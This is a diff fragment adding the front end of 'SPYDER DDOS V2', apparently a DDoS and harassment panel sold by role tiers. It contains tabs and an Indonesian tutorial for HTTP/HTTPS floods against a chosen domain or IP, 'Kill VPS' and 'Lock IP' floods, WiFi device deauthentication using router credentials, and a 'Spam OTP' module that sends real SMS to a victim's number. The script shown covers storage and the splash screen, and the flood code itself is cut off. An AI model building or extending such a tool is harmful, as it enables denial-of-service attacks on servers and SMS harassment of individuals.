+        .wifi-device .dev-info .dev-ip { color: #666; font-size: 11px; }
+        .wifi-device .btn-kill-wifi {
+            padding: 4px 16px;
+            background: #d32f2f;
+            border: none;
+            border-radius: 20px;
+            color: #fff;
+            font-size: 12px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+        .wifi-device .btn-kill-wifi:hover {
+            background: #b71c1c;
+            transform: scale(1.05);
+        }
+        .wifi-device .btn-kill-wifi:disabled {
+            opacity: 0.4;
+            cursor: not-allowed;
+        }
+
+        /* ====== AUDIO ====== */
+        .audio-control {
+            position: fixed;
+            bottom: 30px;
+            right: 30px;
+            z-index: 50;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            background: rgba(0,0,0,0.7);
+            backdrop-filter: blur(14px);
+            padding: 8px 16px 8px 20px;
+            border-radius: 40px;
+            border: 1px solid rgba(200, 50, 50, 0.2);
+            box-shadow: 0 8px 30px rgba(0,0,0,0.7);
+        }
+        .audio-control button {
+            background: none;
+            border: none;
+            color: #b0b0c8;
+            font-size: 18px;
+            cursor: pointer;
+            transition: 0.2s;
+            padding: 4px;
+        }
+        .audio-control button:hover { color: #fff; transform: scale(1.1); }
+        .audio-control input[type="range"] {
+            width: 80px;
+            height: 4px;
+            -webkit-appearance: none;
+            background: #333;
+            border-radius: 4px;
+            outline: none;
+        }
+        .audio-control input[type="range"]::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background: #d32f2f;
+            cursor: pointer;
+        }
+        .audio-control .vol-label {
+            font-size: 12px;
+            color: #8888aa;
+            min-width: 30px;
+            text-align: center;
+            font-weight: 500;
+        }
+
+        /* ====== RESPONSIVE ====== */
+        @media (max-width: 840px) {
+            .panel { width: 96%; left: 2%; top: 2%; padding: 14px 16px; max-height: 94vh; }
+            .form-row { flex-direction: column; gap: 6px; }
+            .btn-group { flex-direction: column; }
+            .btn { min-width: unset; }
+            .stats { gap: 6px 12px; }
+            .stat-item .value { font-size: 18px; }
+            .tab-btn { font-size: 11px; padding: 5px 10px; }
+            .audio-control { bottom: 16px; right: 16px; padding: 6px 12px; }
+            .audio-control input[type="range"] { width: 50px; }
+            .spyder-overlay { display: none; }
+            .login-box { padding: 30px 24px; }
+            .tutorial-box { padding: 20px; }
+            .brand h1 { font-size: 20px; }
+            .header { flex-wrap: wrap; gap: 8px; }
+            .dashboard-thumb { height: 100px; }
+            #splashOverlay .splash-content h1 { font-size: 2.2rem; }
+        }
+    </style>
+</head>
+<body>
+
+<!-- ====== SPLASH SCREEN ====== -->
+<div id="splashOverlay">
+    <div class="splash-video">
+        <video id="splashVideo" autoplay muted loop playsinline>
+            <source src="https://files.catbox.moe/hwkwfo.mp4" type="video/mp4">
+        </video>
+    </div>
+    <div class="splash-content">
+        <h1>🕷️ SPYDER DDOS</h1>
+        <div class="sub">Power by <span>@biscuitMD</span> • 2026</div>
+    </div>
+    <div class="splash-loading">
+        <span class="dot"></span>
+        <span class="dot"></span>
+        <span class="dot"></span>
+    </div>
+    <button class="splash-skip" id="skipSplash">Skip <i class="fas fa-forward"></i></button>
+</div>
+
+<!-- ====== BACKGROUND VIDEO ====== -->
+<div class="bg-video">
+    <video autoplay muted loop playsinline>
+        <source src="https://files.catbox.moe/hwkwfo.mp4" type="video/mp4">
+    </video>
+</div>
+<div class="bg-overlay"></div>
+
+<!-- ====== PARTIKEL ====== -->
+<div class="particles" id="particles"></div>
+<div class="spyder-overlay"><i class="fas fa-spider"></i></div>
+
+<!-- ====== LOGIN OVERLAY ====== -->
+<div class="login-overlay" id="loginOverlay">
+    <div class="login-banner" id="loginBanner">
+        <video autoplay muted loop playsinline>
+            <source src="https://files.catbox.moe/hwkwfo.mp4" type="video/mp4">
+        </video>
+        <button class="skip-btn" id="skipBanner">Skip <i class="fas fa-forward"></i></button>
+    </div>
+    <div class="login-box" id="loginBox">
+        <h1><i class="fas fa-spider"></i> SPYDER DDOS</h1>
+        <p>Login to access the system</p>
+        <div class="input-group">
+            <label><i class="fas fa-user"></i> Username</label>
+            <input type="text" id="loginUsername" placeholder="Enter username" />
+        </div>
+        <div class="input-group">
+            <label><i class="fas fa-lock"></i> Password</label>
+            <input type="password" id="loginPassword" placeholder="Enter password" />
+        </div>
+        <button class="btn-login" id="loginBtn"><i class="fas fa-sign-in-alt"></i> LOGIN</button>
+        <div class="login-error" id="loginError"></div>
+        <div class="login-footer">
+            <div class="credit">Powered by <a href="https://t.me/biscuitMD" target="_blank">biscuitMD</a></div>
+            <div class="social-links">
+                <a href="https://t.me/biscuitMD" target="_blank"><i class="fab fa-telegram"></i> Telegram</a>
+                <a href="https://t.me/Aboutlyd" target="_blank"><i class="fab fa-telegram-plane"></i> Channel</a>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- ====== TUTORIAL OVERLAY ====== -->
+<div class="tutorial-overlay" id="tutorialOverlay">
+    <div class="tutorial-box">
+        <button class="close-tut" id="closeTutorial">&times;</button>
+        <h2><i class="fas fa-graduation-cap"></i> TUTORIAL SPYDER</h2>
+        <div class="tut-section"><h3><i class="fas fa-bolt"></i> DDoS Attack (REAL FLOOD)</h3><p>1. Masukkan <code>target</code> (domain/IP + port opsional).<br>2. Pilih <code>method</code> (HTTP/HTTPS).<br>3. Atur <code>threads</code> (makin tinggi makin brutal).<br>4. Klik <code>START</code> untuk mengirim flood request ke target.<br>5. Pantau <code>requests</code> dan <code>log</code>.<br><span style="color:#ff6b6b;">⚠️ Real HTTP flood — gunakan hanya untuk server sendiri.</span></p></div>
+        <div class="tut-section"><h3><i class="fas fa-lock"></i> Lock IP (REAL FLOOD)</h3><p>1. Masukkan <code>target IP</code> dan <code>port</code>.<br>2. Atur <code>threads</code> dan <code>duration</code>.<br>3. Klik <code>LOCK IP</code> untuk mengirim flood ke IP:port tersebut.<br>4. Klik <code>UNLOCK</code> untuk menghentikan.</p></div>
+        <div class="tut-section"><h3><i class="fas fa-skull"></i> Kill VPS (REAL FLOOD)</h3><p>1. Masukkan <code>VPS IP / Domain</code> dan <code>port</code>.<br>2. Pilih <code>method</code> (HTTP/HTTPS).<br>3. Klik <code>KILL VPS</code> untuk mengirim flood ke VPS.<br>4. Pantau <code>stress</code> dan <code>requests</code>.</p></div>
+        <div class="tut-section"><h3><i class="fas fa-envelope"></i> Spam OTP (REAL SMS)</h3><p>1. Masukkan <code>nomor target</code> dengan kode negara (contoh: 628123456789).<br>2. Atur <code>jumlah</code> OTP.<br>3. Masukkan <code>API KEY</code> Textbelt (gratis: <code>textbelt</code>, terbatas 1/hari).<br>4. Klik <code>SPAM OTP</code> untuk mengirim SMS nyata.<br>5. Pantau <code>sent</code> counter dan log.</p></div>
+        <div class="tut-section"><h3><i class="fas fa-wifi"></i> Kill WiFi</h3><p>1. Klik <code>SCAN</code> untuk mencari perangkat di jaringan.<br>2. Pilih perangkat yang ingin di-kick.<br>3. Klik <code>KILL</code> untuk mengirim deauth ke perangkat.<br><span style="color:#ff6b6b;">⚠️ Gunakan hanya di jaringan sendiri.</span></p></div>
+        <div style="margin-top:12px; color:#8888aa; font-size:12px; border-top:1px solid rgba(255,255,255,0.05); padding-top:12px;">
+            <i class="fas fa-shield-alt"></i> Semua serangan menggunakan request HTTP/HTTPS nyata.
+        </div>
+    </div>
+</div>
+
+<!-- ====== PANEL UTAMA ====== -->
+<div class="panel" id="mainPanel">
+    <div class="header" id="dragHandle">
+        <div class="brand">
+            <span class="icon"><i class="fas fa-spider"></i></span>
+            <h1>SPYDER <small>DDOS V2</small></h1>
+        </div>
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap;">
+            <button class="btn btn-info" id="tutorialBtn" style="min-width:auto; padding:5px 14px; font-size:11px; flex:0;"><i class="fas fa-graduation-cap"></i> Tutorial</button>
+            <span class="user-role-badge" id="userRoleBadge">MEMBER</span>
+            <button class="logout-btn" id="logoutBtn"><i class="fas fa-sign-out-alt"></i></button>
+            <div class="status-led"><span class="dot"></span> ONLINE</div>
+        </div>
+    </div>
+
+    <!-- ====== THUMBNAIL ====== -->
+    <div class="dashboard-thumb" id="dashboardThumb">
+        <img id="thumbImage" src="https://picsum.photos/800/200?random=1" alt="Dashboard Thumbnail" />
+        <div class="thumb-overlay">
+            <span class="thumb-label"><i class="fas fa-image"></i> Dashboard Cover</span>
+            <label class="thumb-change" for="thumbInput">
+                <i class="fas fa-pen"></i> Change
+                <input type="file" id="thumbInput" accept="image/*" />
+            </label>
+        </div>
+    </div>
+
+    <!-- Tab Navigation -->
+    <div class="tab-bar" id="tabBar">
+        <button class="tab-btn active" data-tab="ddos"><i class="fas fa-bolt"></i> DDoS</button>
+        <button class="tab-btn" data-tab="lockip"><i class="fas fa-lock"></i> Lock IP</button>
+        <button class="tab-btn" data-tab="killvps"><i class="fas fa-skull"></i> Kill VPS</button>
+        <button class="tab-btn" data-tab="killwifi"><i class="fas fa-wifi"></i> Kill WiFi</button>
+        <button class="tab-btn" data-tab="spamotp"><i class="fas fa-envelope"></i> Spam OTP</button>
+        <button class="tab-btn" data-tab="tools"><i class="fas fa-wrench"></i> Tools</button>
+        <button class="tab-btn" data-tab="chat"><i class="fas fa-comments"></i> Chat <span class="badge">!</span></button>
+        <button class="tab-btn" data-tab="shop"><i class="fas fa-shopping-cart"></i> Shop</button>
+        <button class="tab-btn" data-tab="profile"><i class="fas fa-user"></i> Profile</button>
+        <button class="tab-btn" data-tab="createacc"><i class="fas fa-user-plus"></i> Create Acc</button>
+        <button class="tab-btn" data-tab="activity"><i class="fas fa-activity"></i> Aktivitas</button>
+        <button class="tab-btn" data-tab="history"><i class="fas fa-clock-rotate-left"></i> History</button>
+    </div>
+
+    <!-- ====== TAB 1: DDoS REAL ====== -->
+    <div class="tab-content active" id="tab-ddos">
+        <div class="form-row">
+            <div class="form-group"><label for="targetDdos"><i class="fas fa-crosshairs"></i> TARGET (domain/IP:port)</label><input type="text" id="targetDdos" placeholder="example.com:8080" value="httpbin.org:80"></div>
+            <div class="form-group"><label for="methodDdos"><i class="fas fa-fire"></i> METHOD</label><select id="methodDdos"><option value="http" selected>HTTP FLOOD</option><option value="https">HTTPS FLOOD</option></select></div>
+            <div class="form-group" style="min-width:90px;"><label for="threadsDdos"><i class="fas fa-bolt"></i> THREADS</label><select id="threadsDdos"><option value="10">10</option><option value="20">20</option><option value="50" selected>50</option><option value="100">100</option><option value="200">200</option><option value="500">500</option></select></div>
+        </div>
+        <div class="btn-group">
+            <button class="btn btn-start" id="startDdos"><i class="fas fa-play"></i> START FLOOD</button>
+            <button class="btn btn-stop" id="stopDdos" disabled><i class="fas fa-stop"></i> STOP</button>
+        </div>
+        <div class="stats" id="statsDdos">
+            <div class="stat-item"><div class="label">STATUS</div><div class="value green" id="statusDdos">● IDLE</div></div>
+            <div class="stat-item"><div class="label">REQUESTS</div><div class="value purple" id="packetDdos">0</div></div>
+            <div class="stat-item"><div class="label">RPS</div><div class="value orange" id="rpsDdos">0</div></div>
+            <div class="stat-item"><div class="label">DURATION</div><div class="value orange" id="durationDdos">00:00</div></div>
+            <div class="stat-item"><div class="label">TARGET</div><div class="value" id="targetDisplayDdos" style="font-size:14px; font-weight:500; color:#aaa;">-</div></div>
+        </div>
+        <div class="log" id="logDdos"><div class="log-entry"><span class="time">[SYSTEM]</span> <span class="blood">🕷️ REAL FLOOD module ready. 🔥</span></div></div>
+    </div>
+
+    <!-- ====== TAB 2: Lock IP (REAL FLOOD) ====== -->
+    <div class="tab-content" id="tab-lockip">
+        <div class="form-row">
+            <div class="form-group"><label for="targetLock"><i class="fas fa-crosshairs"></i> TARGET IP</label><input type="text" id="targetLock" placeholder="192.168.1.1" value="192.168.1.1"></div>
+            <div class="form-group" style="min-width:80px;"><label for="portLock"><i class="fas fa-plug"></i> PORT</label><input type="text" id="portLock" value="80" placeholder="80"></div>
+            <div class="form-group" style="min-width:90px;"><label for="threadsLock"><i class="fas fa-bolt"></i> THREADS</label><select id="threadsLock"><option value="10">10</option><option value="20">20</option><option value="50" selected>50</option><option value="100">100</option><option value="200">200</option><option value="500">500</option></select></div>
+            <div class="form-group" style="min-width:80px;"><label for="durationLock"><i class="fas fa-clock"></i> DURATION (min)</label><input type="number" id="durationLock" value="5" min="1" max="60"></div>
+        </div>
+        <div class="btn-group">
+            <button class="btn btn-start" id="startLock"><i class="fas fa-lock"></i> LOCK IP</button>
+            <button class="btn btn-stop" id="stopLock" disabled><i class="fas fa-unlock"></i> UNLOCK</button>
+        </div>
+        <div class="stats">
+            <div class="stat-item"><div class="label">STATUS</div><div class="value green" id="statusLock">● IDLE</div></div>
+            <div class="stat-item"><div class="label">TARGET</div><div class="value" id="targetDisplayLock" style="font-size:14px; font-weight:500; color:#aaa;">-</div></div>
+            <div class="stat-item"><div class="label">REQUESTS</div><div class="value purple" id="lockPackets">0</div></div>
+        </div>
+        <div class="log" id="logLock"><div class="log-entry"><span class="time">[SYSTEM]</span> <span class="blood">🕷️ Lock IP (REAL FLOOD) module ready.</span></div></div>
+    </div>
+
+    <!-- ====== TAB 3: Kill VPS (REAL FLOOD) ====== -->
+    <div class="tab-content" id="tab-killvps">
+        <div class="form-row">
+            <div class="form-group"><label for="targetKill"><i class="fas fa-crosshairs"></i> VPS IP / DOMAIN</label><input type="text" id="targetKill" placeholder="example.com" value="httpbin.org"></div>
+            <div class="form-group" style="min-width:80px;"><label for="portKill"><i class="fas fa-plug"></i> PORT</label><input type="text" id="portKill" value="80" placeholder="80"></div>
+            <div class="form-group"><label for="methodKill"><i class="fas fa-fire"></i> METHOD</label><select id="methodKill"><option value="http" selected>HTTP</option><option value="https">HTTPS</option></select></div>
+            <div class="form-group" style="min-width:90px;"><label for="threadsKill"><i class="fas fa-bolt"></i> THREADS</label><select id="threadsKill"><option value="10">10</option><option value="20">20</option><option value="50" selected>50</option><option value="100">100</option><option value="200">200</option><option value="500">500</option></select></div>
+        </div>
+        <div class="btn-group">
+            <button class="btn btn-danger" id="startKill"><i class="fas fa-skull"></i> KILL VPS</button>
+            <button class="btn btn-stop" id="stopKill" disabled><i class="fas fa-stop"></i> STOP</button>
+        </div>
+        <div class="stats">
+            <div class="stat-item"><div class="label">STATUS</div><div class="value green" id="statusKill">● IDLE</div></div>
+            <div class="stat-item"><div class="label">TARGET</div><div class="value" id="targetDisplayKill" style="font-size:14px; font-weight:500; color:#aaa;">-</div></div>
+            <div class="stat-item"><div class="label">STRESS</div><div class="value orange" id="stressKill">0%</div></div>
+            <div class="stat-item"><div class="label">REQUESTS</div><div class="value purple" id="killPackets">0</div></div>
+        </div>
+        <div class="log" id="logKill"><div class="log-entry"><span class="time">[SYSTEM]</span> <span class="blood">🕷️ Kill VPS (REAL FLOOD) module ready.</span></div></div>
+    </div>
+
+    <!-- ====== TAB 4: Kill WiFi (REAL DEAUTH) ====== -->
+    <div class="tab-content" id="tab-killwifi">
+        <div class="form-row">
+            <div class="form-group"><label for="wifiTarget"><i class="fas fa-wifi"></i> TARGET NETWORK (192.168.1.1)</label><input type="text" id="wifiTarget" placeholder="192.168.1.1" value="192.168.1.1"></div>
+            <div class="form-group" style="min-width:120px;"><label for="wifiRouterUser"><i class="fas fa-user"></i> Router User</label><input type="text" id="wifiRouterUser" placeholder="admin" value="admin"></div>
+            <div class="form-group" style="min-width:120px;"><label for="wifiRouterPass"><i class="fas fa-lock"></i> Router Pass</label><input type="password" id="wifiRouterPass" placeholder="admin" value="admin"></div>
+        </div>
+        <div class="btn-group">
+            <button class="btn btn-info" id="wifiScanBtn"><i class="fas fa-search"></i> SCAN DEVICES</button>
+            <button class="btn btn-danger" id="wifiKillAllBtn" disabled><i class="fas fa-bolt"></i> KILL ALL</button>
+        </div>
+        <div id="wifiDeviceList" style="margin:12px 0; max-height:200px; overflow-y:auto; background:rgba(0,0,0,0.2); border-radius:16px; padding:10px;">
+            <div style="color:#666; text-align:center; padding:12px;">Klik SCAN untuk mencari perangkat</div>
+        </div>
+        <div class="stats">
+            <div class="stat-item"><div class="label">STATUS</div><div class="value green" id="wifiStatus">● IDLE</div></div>
+            <div class="stat-item"><div class="label">DEVICES</div><div class="value purple" id="wifiCount">0</div></div>
+            <div class="stat-item"><div class="label">KILLED</div><div class="value orange" id="wifiKilled">0</div></div>
+        </div>
+        <div class="log" id="logWifi"><div class="log-entry"><span class="time">[SYSTEM]</span> <span class="blood">🕷️ Kill WiFi module ready. Gunakan dengan bijak.</span></div></div>
+    </div>
+
+    <!-- ====== TAB 5: Spam OTP (REAL SMS) ====== -->
+    <div class="tab-content" id="tab-spamotp">
+        <div class="form-row">
+            <div class="form-group"><label for="targetOtp"><i class="fas fa-phone"></i> NOMOR TARGET</label><input type="text" id="targetOtp" placeholder="628123456789" value="628123456789"></div>
+            <div class="form-group" style="min-width:90px;"><label for="countOtp"><i class="fas fa-envelope"></i> JUMLAH</label><input type="number" id="countOtp" value="10" min="1" max="999"></div>
+        </div>
+        <div class="form-row">
+            <div class="form-group"><label for="otpApiKey"><i class="fas fa-key"></i> API KEY (Textbelt)</label><input type="text" id="otpApiKey" placeholder="textbelt" value="textbelt"></div>
+        </div>
+        <div class="btn-group">
+            <button class="btn btn-start" id="startOtp"><i class="fas fa-paper-plane"></i> SPAM OTP</button>
+            <button class="btn btn-stop" id="stopOtp" disabled><i class="fas fa-stop"></i> STOP</button>
+        </div>
+        <div class="stats">
+            <div class="stat-item"><div class="label">STATUS</div><div class="value green" id="statusOtp">● IDLE</div></div>
+            <div class="stat-item"><div class="label">TARGET</div><div class="value" id="targetDisplayOtp" style="font-size:14px; font-weight:500; color:#aaa;">-</div></div>
+            <div class="stat-item"><div class="label">SENT</div><div class="value purple" id="otpCount">0</div></div>
+        </div>
+        <div class="log" id="logOtp"><div class="log-entry"><span class="time">[SYSTEM]</span> <span class="blood">🕷️ Spam OTP (REAL SMS) module ready.</span></div></div>
+    </div>
+
+    <!-- ====== TAB 6: TOOLS ====== -->
+    <div class="tab-content" id="tab-tools">
+        <h3 style="color:#d32f2f; margin-bottom:12px;"><i class="fas fa-wrench"></i> Tools</h3>
+        <div style="display:grid; grid-template-columns:1fr 1fr; gap:16px; margin-bottom:12px;">
+            <div>
+                <h4 style="color:#b388ff; font-size:14px;"><i class="fas fa-comment"></i> iPhone Quote Chat</h4>
+                <div class="form-group"><label>Nama</label><input type="text" id="iqcName" placeholder="Nama" value="Spyder"></div>
+                <div class="form-group"><label>Teks</label><input type="text" id="iqcText" placeholder="Teks quote" value="Halo dunia!"></div>
+                <div class="form-group"><label>Waktu</label><input type="text" id="iqcTime" placeholder="10:00" value="10:00"></div>
+                <button class="btn btn-purple" id="generateIqcBtn" style="flex:0;"><i class="fas fa-magic"></i> Generate IQC</button>
+            </div>
+            <div>
+                <h4 style="color:#b388ff; font-size:14px;"><i class="fas fa-sticky-note"></i> Stiker Maker</h4>
+                <div class="form-group"><label>Teks Stiker</label><input type="text" id="stickerText" placeholder="Teks stiker" value="SPYDER"></div>
+                <div class="form-group"><label>Warna</label><select id="stickerColor"><option value="#d32f2f">Merah</option><option value="#b388ff">Ungu</option><option value="#69f0ae">Hijau</option><option value="#ffd740">Kuning</option><option value="#40c4ff">Biru</option></select></div>
+                <button class="btn btn-purple" id="generateStickerBtn" style="flex:0;"><i class="fas fa-magic"></i> Generate Stiker</button>
+            </div>
+        </div>
+        <div style="margin-top:10px;">
+            <h4 style="color:#40c4ff; font-size:14px;"><i class="fas fa-link"></i> ToURL - Shortener</h4>
+            <div class="form-row">
+                <div class="form-group"><label>Link Panjang</label><input type="text" id="longUrl" placeholder="https://example.com/very-long-url" value="https://t.me/biscuitMD"></div>
+                <div class="form-group" style="justify-content:flex-end; display:flex; align-items:flex-end;"><button class="btn btn-info" id="generateUrlBtn" style="flex:0;"><i class="fas fa-shorten"></i> Shorten</button></div>
+            </div>
+        </div>
+        <div class="tools-preview" id="toolsPreview">
+            <div style="color:#8888aa;">Preview akan muncul di sini</div>
+        </div>
+    </div>
+
+    <!-- ====== TAB 7: CHAT ====== -->
+    <div class="tab-content" id="tab-chat">
+        <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:10px;">
+            <h3 style="color:#d32f2f; font-family:'Orbitron',sans-serif; font-size:16px;"><i class="fas fa-comments"></i> Global Chat</h3>
+            <span style="font-size:12px; color:#666;" id="chatUserCount">0 online</span>
+        </div>
+        <div class="chat-container" id="chatMessages"><div class="chat-msg"><span class="user">System</span><span class="text">Welcome to Spyder Chat!</span></div></div>
+        <div class="chat-input-row">
+            <input type="text" id="chatInput" placeholder="Type your message..." />
+            <div class="file-upload">
+                <button class="btn btn-info" style="min-width:auto; padding:10px 14px; flex:0;"><i class="fas fa-image"></i></button>
+                <input type="file" id="chatFileInput" accept="image/*" />
+            </div>
+            <button class="btn btn-start" id="chatSendBtn" style="flex:0; min-width:80px; padding:10px 16px;"><i class="fas fa-paper-plane"></i> Send</button>
+        </div>
+        <div style="margin-top:8px; font-size:11px; color:#555;">* Kirim pesan atau gambar (klik ikon gambar).</div>
+    </div>
+
+    <!-- ====== TAB 8: SHOP ====== -->
+    <div class="tab-content" id="tab-shop">
+        <h3 style="color:#d32f2f; margin-bottom:12px;"><i class="fas fa-shopping-cart"></i> Upgrade Role</h3>
+        <div class="shop-grid" id="shopGrid"></div>
+        <div style="margin-top:16px; border-top:1px solid rgba(255,255,255,0.05); padding-top:12px;">
+            <h4 style="color:#b388ff; font-size:14px;"><i class="fas fa-box"></i> Produk Lainnya</h4>
+            <div id="productList" style="margin-top:6px;"></div>
+            <div id="addProductForm" style="display:none; margin-top:12px; background:rgba(0,0,0,0.2); border-radius:16px; padding:14px;">
+                <h5 style="color:#ffd740; font-size:13px;"><i class="fas fa-plus-circle"></i> Add Product (Developer Only)</h5>
+                <div class="form-row">
+                    <div class="form-group"><label>Nama Produk</label><input type="text" id="prodName" placeholder="Nama produk"></div>
+                    <div class="form-group"><label>Harga</label><input type="text" id="prodPrice" placeholder="Rp 10.000"></div>
+                </div>
+                <button class="btn btn-gold" id="addProductBtn" style="flex:0;"><i class="fas fa-plus"></i> Add Product</button>
+                <div id="addProductMsg" style="margin-top:6px; font-size:13px; color:#69f0ae;"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ====== TAB 9: PROFILE ====== -->
+    <div class="tab-content" id="tab-profile">
+        <h3 style="color:#d32f2f; margin-bottom:12px;"><i class="fas fa-user"></i> Profile</h3>
+        <div class="profile-info" id="profileInfo">
+            <p><span class="label">Username</span> <span class="value" id="profileUsername">-</span></p>
+            <p><span class="label">Role</span> <span class="value" id="profileRole">-</span></p>
+            <p><span class="label">Password</span> <span class="value" id="profilePassword">-</span></p>
+            <p><span class="label">Account Created</span> <span class="value" id="profileCreated">-</span></p>
+            <p><span class="label">Expiry</span> <span class="value" id="profileExpiry">-</span></p>
+        </div>
+        <div style="margin-top:12px;">
+            <h4 style="color:#b388ff; font-size:14px;"><i class="fas fa-users"></i> Users with Access</h4>
+            <div id="accessUserList" style="max-height:150px; overflow-y:auto; background:rgba(0,0,0,0.2); border-radius:12px; padding:10px; margin-top:6px;">
+                <div style="color:#666; font-size:13px;">Loading...</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ====== TAB 10: CREATE ACCOUNT ====== -->
+    <div class="tab-content" id="tab-createacc">
+        <h3 style="color:#d32f2f; margin-bottom:12px;"><i class="fas fa-user-plus"></i> Create Account</h3>
+        <div class="form-row">
+            <div class="form-group"><label>Username</label><input type="text" id="newUsername" placeholder="newuser"></div>
+            <div class="form-group"><label>Password</label><input type="password" id="newPassword" placeholder="password"></div>
+        </div>
+        <div class="form-row">
+            <div class="form-group"><label>Role</label><select id="newRole"><option value="member">Member</option><option value="reseller">Reseller</option><option value="admin">Admin</option><option value="owner">Owner</option><option value="developer">Developer</option></select></div>
+            <div class="form-group"><label>Durasi (hari, 0 = permanen)</label><input type="number" id="newExpiry" value="0" min="0"></div>
+        </div>
+        <button class="btn btn-success" id="createAccountBtn"><i class="fas fa-plus"></i> CREATE</button>
+        <div id="createAccountMsg" style="margin-top:8px; font-size:14px; color:#69f0ae;"></div>
+        <div style="margin-top:16px; border-top:1px solid rgba(255,255,255,0.05); padding-top:12px;">
+            <h4 style="color:#9999bb;">Existing Users</h4>
+            <div id="userList" style="font-size:13px; color:#b0b0c8; max-height:150px; overflow-y:auto;"></div>
+        </div>
+    </div>
+
+    <!-- ====== TAB 11: AKTIVITAS ====== -->
+    <div class="tab-content" id="tab-activity">
+        <h3 style="color:#d32f2f; margin-bottom:12px;"><i class="fas fa-activity"></i> Aktivitas Pengguna</h3>
+        <p style="color:#9999bb; font-size:13px; margin-bottom:10px;">Hanya Developer yang dapat melihat aktivitas.</p>
+        <div id="activityContainer" style="max-height:300px; overflow-y:auto; background:rgba(0,0,0,0.3); border-radius:16px; padding:10px;">
+            <div style="color:#666; font-size:13px; text-align:center;">Belum ada aktivitas</div>
+        </div>
+    </div>
+
+    <!-- ====== TAB 12: HISTORY ====== -->
+    <div class="tab-content" id="tab-history">
+        <h3 style="color:#d32f2f; margin-bottom:12px;"><i class="fas fa-clock-rotate-left"></i> Attack History</h3>
+        <p style="color:#9999bb; font-size:13px; margin-bottom:10px;">Daftar target yang pernah diserang.</p>
+        <div id="attackHistoryContainer" class="history-list">
+            <div style="color:#666; text-align:center; padding:12px;">Belum ada serangan.</div>
+        </div>
+    </div>
+
+</div>
+
+<!-- ====== AUDIO CONTROL ====== -->
+<div class="audio-control">
+    <button id="audioPlayBtn"><i class="fas fa-play"></i></button>
+    <input type="range" id="audioVolume" min="0" max="100" value="15" />
+    <span class="vol-label" id="volLabel">15%</span>
+    <button id="audioMuteBtn"><i class="fas fa-volume-up"></i></button>
+</div>
+<audio id="bgMusic" loop>
+    <source src="https://www.bensound.com/bensound-music/bensound-creepy.mp3" type="audio/mpeg">
+    <source src="https://www.bensound.com/bensound-music/bensound-darkness.mp3" type="audio/mpeg">
+    <source src="https://www.bensound.com/bensound-music/bensound-mysterious.mp3" type="audio/mpeg">
+</audio>
+
+<script>
+    (function() {
+        'use strict';
+
+        // ============================================================
+        // 0. STORAGE KEYS
+        // ============================================================
+        const STORAGE_KEY = 'spyder_users';
+        const CHAT_KEY = 'spyder_chat';
+        const ACTIVITY_KEY = 'spyder_activity';
+        const PRODUCT_KEY = 'spyder_products';
+        const HISTORY_KEY = 'spyder_attack_history';
+        const THUMB_KEY = 'spyder_thumb';
+        const SPLASH_VIDEO_KEY = 'spyder_splash_video';
+
+        function getUsers() {
+            try { const data = localStorage.getItem(STORAGE_KEY); return data ? JSON.parse(data) : {}; } catch { return {}; }
+        }
+        function saveUsers(users) { localStorage.setItem(STORAGE_KEY, JSON.stringify(users)); }
+
+        function getChatMessages() {
+            try { const data = localStorage.getItem(CHAT_KEY); return data ? JSON.parse(data) : []; } catch { return []; }
+        }
+        function saveChatMessages(msgs) { localStorage.setItem(CHAT_KEY, JSON.stringify(msgs)); }
+
+        function getActivities() {
+            try { const data = localStorage.getItem(ACTIVITY_KEY); return data ? JSON.parse(data) : []; } catch { return []; }
+        }
+        function saveActivities(acts) { localStorage.setItem(ACTIVITY_KEY, JSON.stringify(acts)); }
+
+        function getProducts() {
+            try { const data = localStorage.getItem(PRODUCT_KEY); return data ? JSON.parse(data) : []; } catch { return []; }
+        }
+        function saveProducts(prods) { localStorage.setItem(PRODUCT_KEY, JSON.stringify(prods)); }
+
+        function getHistory() {
+            try { const data = localStorage.getItem(HISTORY_KEY); return data ? JSON.parse(data) : []; } catch { return []; }
+        }
+        function saveHistory(history) { localStorage.setItem(HISTORY_KEY, JSON.stringify(history)); }
+
+        function addHistory(target, type, status) {
+            const history = getHistory();
+            history.unshift({ target, type, status, time: new Date().toLocaleString() });
+            if (history.length > 100) history.length = 100;
+            saveHistory(history);
+            renderHistory();
+        }
+
+        function renderHistory() {
+            const container = document.getElementById('attackHistoryContainer');
+            const history = getHistory();
+            if (history.length === 0) {
+                container.innerHTML = '<div style="color:#666; text-align:center; padding:12px;">Belum ada serangan.</div>';
+                return;
+            }
+            container.innerHTML = '';
+            history.forEach(h => {
+                const div = document.createElement('div');
+                div.className = 'history-item';
+                const statusClass = h.status === 'Killed' ? 'killed' : '';
+                div.innerHTML = `
+                    <span class="h-target">${h.target}</span>
+                    <span class="h-status ${statusClass}">${h.type} — ${h.status}</span>
+                    <span class="h-time">${h.time}</span>
+                `;
+                container.appendChild(div);
+            });
+        }
+
+        function getSplashVideo() {
+            try { return localStorage.getItem(SPLASH_VIDEO_KEY) || ''; } catch { return ''; }
+        }
+        function saveSplashVideo(url) {
+            localStorage.setItem(SPLASH_VIDEO_KEY, url);
+        }
+
+        function getThumb() {
+            try { return localStorage.getItem(THUMB_KEY) || 'https://picsum.photos/800/200?random=1'; } catch { return 'https://picsum.photos/800/200?random=1'; }
+        }
+        function saveThumb(url) {
+            localStorage.setItem(THUMB_KEY, url);
+        }
+
+        // ============================================================
+        // 1. SPLASH SCREEN
+        // ============================================================
+        const splashOverlay = document.getElementById('splashOverlay');
+        const splashVideo = document.getElementById('splashVideo');
+        const skipSplash = document.getElementById('skipSplash');
+
+        // Load custom splash video if exists
+        const savedSplash = getSplashVideo();
+        if (savedSplash) {
+            splashVideo.src = savedSplash;
+            splashVideo.load();
+        }
+
+        // Skip splash
+        skipSplash.addEventListener('click', () => {
+            splashOverlay.classList.add('hidden');
+            setTimeout(() => { splashOverlay.style.display = 'none'; }, 800);
+        });
+
+        // Auto-hide after 5 seconds
+        setTimeout(() => {
+            if (!splashOverlay.classList.contains('hidden')) {
+                splashOverlay.classList.add('hidden');
+                setTimeout(() => { splashOverlay.style.display = 'none'; }, 800);
+            }
+        }, 5000);
+
+        // Allow changing splash video via double-click on splash
